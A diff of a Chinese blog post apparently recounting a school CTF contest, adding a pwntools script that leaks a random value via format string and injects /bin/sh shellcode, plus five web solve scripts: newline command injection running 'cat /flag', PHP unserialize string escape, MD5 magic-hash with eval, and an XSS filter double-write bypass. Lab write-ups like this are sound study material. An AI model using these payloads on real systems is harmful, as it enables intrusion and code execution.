@@ -5,12 +5,12 @@ date: "2026-04-15 23:00:00"
 category: "CTF / Writeup"
 order: 1
 tags: ["Writeup", "Reverse", "Misc", "Windows"]
-description: "打完 4.15 校内特长班赛的完整复盘：四道逆向题（Voip、CrackMe3 魔改 RC4 爆破、c02easyre、c02reverse1）、一道格式化字符串 Pwn、三道 Misc，以及赛场上为了同时连实验室靶机内网和公网搞出来的 Windows 双网关静态路由分流小技巧"
+description: "打完 4.15 校内特长班赛的完整复盘：四道逆向题（Voip、CrackMe3 魔改 RC4 爆破、c02easyre、c02reverse1）、一道格式化字符串 Pwn、五道 Web 基础题（agent 代打 + 事后补原理）、三道 Misc，以及赛场上为了同时连实验室靶机内网和公网搞出来的 Windows 双网关静态路由分流小技巧"
 pinned: false
 draft: false
 ---
 
-4 月 15 号的校内特长班赛打完了，一上来点开逆向区直接有种回老家的亲切感，把这次做出来的 **Reverse 四题、Pwn 一题、Misc 三题**，加上现场为了解决“内网打靶机但同时要连公网”折腾出来的 **Windows 双网卡静态路由分流方案** 一块整理成 WP 留个档
+4 月 15 号的校内特长班赛打完了，一上来点开逆向区直接有种回老家的亲切感，把这次做出来的 **Reverse 四题、Pwn 一题、Web 五题、Misc 三题**，加上现场为了解决“内网打靶机但同时要连公网”折腾出来的 **Windows 双网卡静态路由分流方案** 一块整理成 WP 留个档
 
 ---
 
@@ -113,16 +113,207 @@ print("".join(chr(i) for i in raw_data))
 
 ---
 
-## 二、Pwn 顺手记：格式化字符串泄露随机数
+## 二、Pwn 顺手记：格式化字符串泄露随机数 + RWX 段打 Shellcode
 
-之前队伍里的 Pwn 手跑路了，我被迫稍微补了点 Pwn 基础，结果这次一看到猜数游戏题直接顺手就拿下了：
-- 程序从 `/dev/urandom` 生成一个真随机数存进栈变量 `v7`，按理说根本猜不中；
-- 但前面读用户名 `name`（限 6 字节）时直接用了不带格式串的 `printf(s)`，存在经典**格式化字符串漏洞**；
-- 测好栈偏移后发送 `%8$p` 即可精准把栈上这轮生成的 `v7` 十六进制原值打印出来，转成十进制填进 `ans` 校验通过，后面触发目标逻辑就能拿到 `flag{E4sy_Fmt_Str1ng_vU1n}`
+之前队伍里的 Pwn 手跑路了，我被迫稍微补了点 Pwn 基础，结果这次一看到猜数游戏题（靶机 `192.168.1.43:9999`，Linux 64 位控制台程序）直接顺手就拿下了：
+
+1. **真随机数 ≠ 不可泄露**：程序从 `/dev/urandom` 生成一个真随机数存进栈变量 `v7`，按理说根本猜不中；
+2. **格式化字符串漏洞**：前面读用户名 `name`（限 6 字节）时直接用了不带格式串的 `printf(s)`——经典格式化字符串漏洞，测好栈偏移后发送 `%8$p` 即可精准把栈上这轮生成的 `v7` 十六进制原值打印出来；
+3. **绕过校验**：程序执行 `if (v6 == v7)`，把泄露的十六进制转回十进制填进 `ans` 即可通过；
+4. **RWX 段注入 Shellcode**：条件成立后程序“贴心地”用 `mmap` 开了一段权限为 7（可读可写可执行）的内存，`read` 允许写入最大 `0x200` 字节并直接强转指针执行 `((void (*)(void))dest)();`——没有任何限制，直接打入生成 `/bin/sh` 的机器码即可
+
+极简思路：`%8$p` 探针拿到本轮随机数 → 发送正确答案 → 填充 comment → 贴入 Shellcode → 拿 Shell：
+
+```python
+from pwn import *
+
+context.arch = 'amd64'
+context.os = 'linux'
+
+io = remote('192.168.1.43', 9999)
+
+# 1. 泄露真随机数
+io.sendafter(b"name: \n", b"%8$p\n")
+leak_data = io.recvuntil(b",", drop=True).decode().strip()
+v7_value = int(leak_data, 16)
+
+# 2. 发送答案与评论绕过检查
+io.sendlineafter(b"ans:", str(v7_value).encode())
+io.sendafter(b"comment: \n", b"pwned\n")
+
+# 3. 注入 Shellcode 并交互
+io.send(asm(shellcraft.sh()))
+io.interactive()
+```
+
+跑完直接拿到远程交互式 Shell，`cat flag` 收工：`flag{E4sy_Fmt_Str1ng_vU1n}`
 
 ---
 
-## 三、Misc（又回老家了，做出来三道）
+## 三、Web 顺手记：agent 代打，赛后补原理
+
+我们队 web 手是个人物，所以 web 我基本没怎么学——好在这次公告允许配合 AI，agent+skills 直接乱杀了一波，我在后面疯狂扣 666；赛后我把这几道题的原理重新过了一遍，整理在这留个档（靶机都是校内网段的本地实例，IP 开头 `192.168.1.*`）
+
+### 1. `Robots`：robots.txt 藏入口 + 换行符绕过命令注入黑名单（192.168.1.148）
+
+首页只有一句 `Find me!`，翻 `robots.txt` 直接翻出隐藏页面：
+
+```text
+User-agent: *
+Disallow:1af3223f1176293c.php
+```
+
+该页面接收 `ip` 参数并直接拼接进 `shell_exec('ping -c 1 ' . $target)`；源码里的黑名单替换掉了 `& ; | - $ ( ) \`` 和 `||`，唯独没处理换行符——`%0A` 直接拼接第二条命令：
+
+```python
+import re
+import requests
+
+base = "http://192.168.1.148"
+
+# 先从 robots.txt 提取隐藏路径
+robots = requests.get(f"{base}/robots.txt", timeout=5).text
+path = re.search(r"Disallow:(\S+)", robots).group(1)
+
+# 换行绕过黑名单，追加 cat /flag
+payload = "127.0.0.1\ncat /flag"
+resp = requests.get(f"{base}/{path}", params={"ip": payload}, timeout=5).text
+print(re.search(r"(flag\{[^}]+\})", resp).group(1))
+# flag{F1B5284149D5D194D4BCD126FEA94684}
+```
+
+### 2. `PHP Filtered Unserialize`：过滤后反序列化的字符串逃逸（192.168.1.149）
+
+源码直接泄露，核心是经典的“过滤后反序列化”问题：先 `serialize()`、再删除 `abc|zxhh`、最后 `unserialize()`——过滤发生在序列化之后，长度标记还是旧值、内容却变短了，于是产生长度错位：
+
+```php
+$new = filter(serialize($login));
+$last = unserialize($new);
+if ($last['money'] < 1000) {
+    echo "You need more money";
+} else {
+    echo file_get_contents('flag.php');
+}
+```
+
+思路：`name` 里塞一段恰好能被删干净的填充串，把序列化串“吃短”造成错位；`pwd` 里塞伪造好的序列化片段，最终让反序列化结果里长出 `money => "1000"`：
+
+```python
+from urllib.parse import quote
+from urllib.request import urlopen
+import re
+
+
+def removable(n: int) -> str:
+    # 拼一段长度恰好为 n、全部由可被过滤串组成的填充
+    for b in range(n // 4, -1, -1):
+        rem = n - 4 * b
+        if rem % 3 == 0:
+            return "zxhh" * b + "abc" * (rem // 3)
+    raise ValueError(f"cannot build removable string of length {n}")
+
+
+pwd = '";s:1:"a";s:1:"b";s:5:"money";s:4:"1000";}'
+prefix = f'";s:3:"pwd";s:{len(pwd)}:"'
+name = removable(len(prefix))
+
+url = "http://192.168.1.149/?name=" + quote(name) + "&pwd=" + quote(pwd)
+with urlopen(url, timeout=10) as response:
+    body = response.read().decode("utf-8", "replace")
+
+print(re.search(r"flag\{[^}]+\}", body).group(0))
+# flag{2351A144F2F5648701BA783CCCAFED68}
+```
+
+服务端会把过滤后的序列化结果回显出来，可以直观验证错位是否成功：
+
+```text
+a:3:{s:4:"name";s:18:"";s:3:"pwd";s:42:"";s:1:"a";s:1:"b";s:5:"money";s:4:"1000";}
+```
+
+### 3. `Hidden Flag Header`：flag 藏在 302 跳转的响应头里（192.168.1.233）
+
+页面提示 flag 在 `flag.php`，但直接访问只会落到 `Not Found`——因为程序先返回一个 `302`、把 flag Base64 后塞进自定义响应头，再把客户端重定向到 `404.php`，普通浏览器视角永远只看到假报错页：
+
+```http
+HTTP/1.1 302 Found
+Flag: ZmxhZ3s0MjliZDA4NzEyNTJiOGZmMjYzZGM3NGE0NzZiN2FhNX0=
+location: 404.php
+```
+
+```python
+from base64 import b64decode
+from urllib.request import build_opener, HTTPRedirectHandler
+
+
+class NoRedirect(HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+opener = build_opener(NoRedirect)
+response = opener.open("http://192.168.1.233/flag.php", timeout=10)
+print(b64decode(response.headers["Flag"]).decode())
+# flag{429bd0871252b8ff263dc74a476b7aa5}
+```
+
+### 4. `web security`：MD5 魔术哈希 + 数组绕过 + eval 执行点（192.168.1.123）
+
+访问 `/?52384=1` 触发 `show_source(__FILE__)` 直接泄源码，三个考点串成一条链：
+
+1. `md5($_GET['a']) == md5('s155964671a') && substr($_GET['a'],-1) == 8`——`s155964671a` 的 MD5 是 `0e3427...` 形式的“魔术哈希”（`0e` 开头在弱比较 `==` 下被当成科学计数法的 0），而 `240610708` 的 MD5 同样 `0e` 开头且末位恰好是 `8`，条件直接成立
+2. `preg_match("/goodjob/", $_GET['b']) === FALSE && strpos($_GET['b'], 'goodjob') !== FALSE`——传数组 `b[]=goodjob`，`preg_match()` 返回 `FALSE`，而 `strpos()` 处理数组后并非 `FALSE`，两个条件同时满足
+3. `@eval("var_dump($text);")`——传 `d=$flag`，实际执行的就成了 `var_dump($flag);`，直接把 flag 变量打印出来
+
+```python
+import re
+import urllib.parse
+import urllib.request
+
+params = [("a", "240610708"), ("b[]", "goodjob"), ("d", "$flag")]
+url = "http://192.168.1.123/?" + urllib.parse.urlencode(params)
+with urllib.request.urlopen(url, timeout=10) as resp:
+    body = resp.read().decode("utf-8", "ignore")
+
+m = re.search(r"flag\{([^}]+)\}", body)
+print("flag{" + m.group(1) + "}")
+print("nsfocus{" + m.group(1) + "}")
+# nsfocus{1462b4dc702ee008fcb1dceae2cb7f3e}
+```
+
+### 5. `xss`：黑名单单轮替换 → 双写绕过（192.168.1.243）
+
+`keyword` 参数被反射进 `<input value="...">` 属性，服务端不做转义而是单轮删除“危险字符串”（`onfocus` 被删成 `focus`、`script` 直接没了），题目页面还贴心提示了 `double`——**双写绕过**：`oonnfocus` 删一轮后变回 `onfocus`，`aalertlert` 变回 `alert`
+
+payload：`" autofocus oonnfocus=aalertlert() x="`，过滤后页面留下：
+
+```html
+<input name=keyword  value="" autofocus onfocus=alert() x="">
+```
+
+输入框自动获得焦点，`onfocus=alert()` 立刻触发。页面加载的 `/js/IE8.js` 重写了 `window.alert`——不弹框，而是显示一个硬编码 key，把其中 `\x..` 十六进制串解出来就是最终答案：
+
+```python
+import re
+import requests
+
+BASE = "http://192.168.1.243"
+PAYLOAD = '" autofocus oonnfocus=aalertlert() x="'
+
+r = requests.get(f"{BASE}/level.php", params={"keyword": PAYLOAD}, timeout=10)
+# 过滤后应残留：<input name=keyword value="" autofocus onfocus=alert() x="">
+assert "autofocus onfocus=alert()" in r.text
+
+js = requests.get(f"{BASE}/js/IE8.js", timeout=10).text
+hex_bytes = re.findall(r"\\x[0-9a-fA-F]{2}", js)
+decoded = bytes.fromhex("".join(x[2:] for x in hex_bytes)).decode()
+print(decoded.split("Key: ", 1)[1])
+# bda485d12e1t15l0
+```
+
+---
+
+## 四、Misc（又回老家了，做出来三道）
 
 ### 1. `c03_crc32`：5 字节明文 CRC32 碰撞
 ZIP 里三个 `key` 文件大小全都只有 **5 字节**，且提示密码是大写字母，ZIP 目录直接暴露了各自的 CRC32：
@@ -171,9 +362,9 @@ with zipfile.ZipFile("crc32.zip") as zf:
 
 ---
 
-## 四、赛场彩蛋：用双网卡 + Windows 静态路由表，同时连内网靶机和公网！
+## 五、赛场彩蛋：用双网卡 + Windows 静态路由表，同时连内网靶机和公网！
 
-这次比赛公告允许配合 AI 工具（顺带帮我把不熟的 Web 方向几道基础题也补看了一遍原理，像 `robots.txt` 隐藏页、PHP 过滤后反序列化字符串逃逸、302 跳转隐藏响应头和 MD5 弱比较），现场最卡人的反而是个网络工程问题：**实验室靶机在纯内网，连上实验室 WiFi 就上不了公网，来回切网巨折磨！**
+这次比赛公告允许配合 AI 工具（Web 方向几道基础题的完整复盘单独整理在第三节了），现场最卡人的反而是个网络工程问题：**实验室靶机在纯内网，连上实验室 WiFi 就上不了公网，来回切网巨折磨！**
 
 ![赛场同时打通内网与公网环境记录](/media/20260415-ctf-agent.webp)
 
